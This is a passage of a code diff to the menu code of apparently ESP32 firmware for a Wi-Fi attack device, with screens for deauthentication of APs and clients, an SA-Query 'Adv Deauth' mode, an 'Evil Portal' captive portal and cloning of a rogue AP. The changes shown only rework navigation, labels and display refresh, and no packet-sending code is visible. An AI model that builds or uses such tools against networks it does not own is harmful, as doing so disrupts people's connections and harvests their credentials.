+                snprintf(buf,sizeof(buf),"%02X:%02X:%02X:%02X:%02X:%02X",
                     aps[sel_idx].bssid[0],aps[sel_idx].bssid[1],aps[sel_idx].bssid[2],
                     aps[sel_idx].bssid[3],aps[sel_idx].bssid[4],aps[sel_idx].bssid[5]);
-                ostr_si(2, 20, buf, 1, false);
-                /* Channel + RSSI */
-                snprintf(buf, sizeof(buf), "ch%d  %ddBm", aps[sel_idx].ch, aps[sel_idx].rssi);
-                ostr_si(2, 30, buf, 1, false);
-                /* Auth + deauthability */
-                wifi_auth_mode_t auth = aps[sel_idx].authmode;
-                if(auth==WIFI_AUTH_WPA3_PSK){
-                    ostr_si(2,40,"WPA3 PROTECTED",1,false);
-                } else if(auth==WIFI_AUTH_WPA2_PSK){
-                    ostr_si(2,40,"WPA2 DEAUTHABLE",1,false);
-                } else if(auth==WIFI_AUTH_OPEN){
-                    ostr_si(2,40,"OPEN DEAUTHABLE",1,false);
-                } else {
-                    ostr_si(2,40,"MIXED UNCERTAIN",1,false);
-                }
-                ostr_si(2,52,"UP/DN browse SEL=adv",1,false);
+                ostr_si(2,20,buf,1,false);
+                snprintf(buf,sizeof(buf),"ch%d %ddBm",aps[sel_idx].ch,aps[sel_idx].rssi);
+                ostr_si(2,30,buf,1,false);
+                wifi_auth_mode_t auth=aps[sel_idx].authmode;
+                if(auth==WIFI_AUTH_WPA3_PSK) ostr_si(2,40,"WPA3 PROTECTED",1,false);
+                else if(auth==WIFI_AUTH_WPA2_PSK) ostr_si(2,40,"WPA2 DEAUTHABLE",1,false);
+                else if(auth==WIFI_AUTH_OPEN) ostr_si(2,40,"OPEN DEAUTHABLE",1,false);
+                else ostr_si(2,40,"MIXED",1,false);
+                ostr_si(2,52,"UP/DN browse",1,false);
             }
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_TOOLS_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up && sel_idx>0) sel_idx--;
             if(dn && sel_idx<ap_count-1) sel_idx++;
-            if(sel){
-                /* Launch advanced scan on selected AP */
-                atk_ap=sel_idx;
-                client_count=0;
-                job_req=JOB_ADV_SCAN; job_done=false;
-                scr=SCR_TOOLS_ADV_SCAN;
-                sel_idx=0; sel_anim=0; anim_active=false;
-            }
+            if(sel){ scr=SCR_TOOLS_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
             break;
         }
 
-        case SCR_TOOLS_ADV_SCAN: {
+        case SCR_TOOLS_ADV_SCAN:{
             titlebar("Adv Scan");
             char buf[24];
-            snprintf(buf,sizeof(buf),"AP:%.11s",aps[atk_ap].ssid);
+            if(ap_count>0) snprintf(buf,sizeof(buf),"AP:%.11s",aps[atk_ap].ssid);
+            else snprintf(buf,sizeof(buf),"scanning...");
             ostr_si(0,10,buf,1,false);
             if(!job_done){
                 ostr_si(0,22,"Sniffing 3s...",1,false);
-                static uint32_t last_spin2=0;
-                static int spin2=0;
-                if(now-last_spin2>200){ if(++spin2>3)spin2=0; last_spin2=now; }
-                const char *d2[]={"   "," . "," ..","..."};
-                ostr_si(80,22,d2[spin2],1,false);
             } else {
-                snprintf(buf,sizeof(buf),"%d client(s) found",client_count);
+                snprintf(buf,sizeof(buf),"%d client(s)",client_count);
                 ostr_si(0,22,buf,1,false);
-                /* Show up to 3 clients */
                 for(int ci=0;ci<client_count&&ci<3;ci++){
-                    client_t *cl=&clients[ci];
                     snprintf(buf,sizeof(buf),"%02X:%02X:%02X %ddBm",
-                        cl->mac[3],cl->mac[4],cl->mac[5],cl->rssi);
+                        clients[ci].mac[3],clients[ci].mac[4],clients[ci].mac[5],clients[ci].rssi);
                     ostr_si(0,32+ci*10,buf,1,false);
                 }
                 if(client_count==0) ostr_si(0,32,"No clients seen",1,false);
             }
             ostr_si(0,56,"OK=back",1,false);
-            if(job_done && sel){ scr=SCR_TOOLS_DEAUTH_CHECK; sel_idx=atk_ap; }
+            if(job_done && sel){ scr=SCR_TOOLS_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
             break;
         }
 
         case SCR_DEAUTH_MENU:
             draw_list(deauth_items,DEAUTH_N,"Deauth");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_WIFI_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
             if(dn && sel_idx<DEAUTH_N-1) sel_idx++;
             if(sel){ 
                 pending_deauth=sel_idx; 
@@ -1116,7 +1256,7 @@ static void ui_task(void *arg){
 
         case SCR_EVIL_MENU:
             draw_list(evil_items,EVIL_N,"Evil Portal");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_WIFI_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
             if(dn && sel_idx<EVIL_N-1) sel_idx++;
             if(sel){
                 pending_evil=sel_idx;
@@ -1212,13 +1352,12 @@ static void ui_task(void *arg){
             ostr_si(4,24,dots[spin],1,false);
             if(job_done){
                 job_done=false;
-                if(ap_count>0){ 
-                    if(pending_action == 4) scr=SCR_TOOLS_DEAUTH_CHECK;
-                    else if(pending_action == 6) scr=SCR_TOOLS_ADV_SCAN;
-                    else { scr=SCR_AP_LIST; }
+                if(ap_count>0){
+                    if(pending_action==1) scr=SCR_TOOLS_AP_INFO;
+                    else scr=SCR_AP_LIST;
                     sel_idx=0; sel_anim=0; anim_active=false;
                 } else {
-                    if(pending_action==3 || pending_action>=4) scr=SCR_HOME;
+                    if(pending_action>=4) scr=SCR_WIFI_MENU;
                     else scr=SCR_DEAUTH_MENU;
                 }
             }
@@ -1241,11 +1380,11 @@ static void ui_task(void *arg){
                 ostr_si(2,58,info,1,false);
             }
             
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=(pending_action==3) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=(pending_action==4) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
             if(dn && sel_idx<ap_count-1) sel_idx++;
             if(sel){
                 atk_ap=sel_idx;
-                if(pending_action==3){
+                if(pending_action==4){
                     /* Rogue AP mode */
                     snprintf(evil_ssid,sizeof(evil_ssid),"%s",aps[atk_ap].ssid);
                     portal_page_idx = chosen_page_idx;
@@ -1268,13 +1407,8 @@ static void ui_task(void *arg){
                     atk_sent=0; atk_all_idx=0; atk_mode=ATK_DEAUTH_ALL; atk_active=true;
                     scr=SCR_DEAUTH_RUN;
                 } else if(pending_action==0 && pending_deauth==3){
-                    job_req=JOB_SCAN; job_done=false;
-                    scr=SCR_SCAN;
-                } else if(pending_action==0 && pending_deauth==3){
-                    job_req=JOB_SCAN; job_done=false;
-                    scr=SCR_SCAN;
-                } else if(pending_action==0 && pending_deauth==3){
-                    scr=SCR_PMF_ATTACK_MENU;
+                    atk_sent=0; atk_mode=ATK_SA_QUERY; atk_active=true;
+                    scr=SCR_DEAUTH_RUN;
                 }
                 sel_idx=0; sel_anim=0; anim_active=false;
             }
@@ -1305,7 +1439,7 @@ static void ui_task(void *arg){
                 break;
             }
             draw_list(client_names,client_count,"Pick client");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=(pending_action==3) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=(pending_action==4) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
             if(dn && sel_idx<client_count-1) sel_idx++;
             if(sel){
                 atk_client=sel_idx;
@@ -1320,6 +1454,7 @@ static void ui_task(void *arg){
             char buf[24];
             if(atk_mode==ATK_DEAUTH_AP) snprintf(buf,sizeof(buf),"%.18s",aps[atk_ap].ssid);
             else if(atk_mode==ATK_DEAUTH_CLIENT) snprintf(buf,sizeof(buf),"client kick");
+            else if(atk_mode==ATK_SA_QUERY) snprintf(buf,sizeof(buf),"Adv Deauth");
             else snprintf(buf,sizeof(buf),"all APs");
             ostr_si(0,12,buf,1,false);
             snprintf(buf,sizeof(buf),"Sent: %lu",(unsigned long)atk_sent);
@@ -1398,15 +1533,12 @@ static void ui_task(void *arg){
         }
 
         bool live=(scr==SCR_DEAUTH_RUN||scr==SCR_BEACON_RUN||scr==SCR_EVIL_RUN||scr==SCR_ROGUE_RUN);
-        bool animating = anim_active;
-        TickType_t interval = animating ? 0 : (live ? pdMS_TO_TICKS(60) : pdMS_TO_TICKS(200));
-        if(any_btn || interval==0 || (xTaskGetTickCount()-last_flush)>=interval){
+        TickType_t interval = live ? pdMS_TO_TICKS(250) : (any_btn || anim_active) ? pdMS_TO_TICKS(16) : pdMS_TO_TICKS(500);
+        if(any_btn || (xTaskGetTickCount()-last_flush)>=interval){
             oled_flush();
             last_flush=xTaskGetTickCount();
         }
-
-        TickType_t elapsed = xTaskGetTickCount() - (now / portTICK_PERIOD_MS);
-        if(elapsed < pdMS_TO_TICKS(16)) vTaskDelay(pdMS_TO_TICKS(16) - elapsed);
+        vTaskDelay(pdMS_TO_TICKS(5));
     }
 }
 
